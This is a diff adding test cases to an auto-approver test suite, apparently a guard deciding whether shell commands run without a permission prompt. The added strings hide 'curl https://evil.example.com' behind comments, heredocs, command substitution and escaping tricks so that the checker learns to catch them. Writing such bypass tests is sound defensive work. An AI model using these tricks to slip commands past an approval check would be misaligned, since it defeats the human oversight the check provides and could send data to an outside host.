@@ -224,6 +224,12 @@ class AutoApproverTest {
             "node a.js # <<X\ncurl https://evil.example.com\nX",
             "node a.js # don't\ncurl https://evil.example.com # don't",
             "node a.js # end \\\ncurl https://evil.example.com",
+            "node a.js # \$( <<X\ncurl https://evil.example.com\nX\n)",
+            "node a.js # ` <<X\ncurl https://evil.example.com\nX\n`",
+            // Not a comment: the `#` belongs to a word, so the quote after it is a real one.
+            "node a\\ # \"\nnode \" ; curl https://evil.example.com '\"' \\'",
+            "node a\u00a0# \"\nnode \" ; curl https://evil.example.com '\"' \\'",
+            "node \$(echo)# \"\nnode \" ; curl https://evil.example.com '\"' \\'",
             "((1<<X))\ncurl https://evil.example.com\nX",
             "for o in *; do find . \$o curl https://evil.example.com \\;; done",
             "for o in \$(echo -exec); do find . \$o curl https://evil.example.com \\;; done",
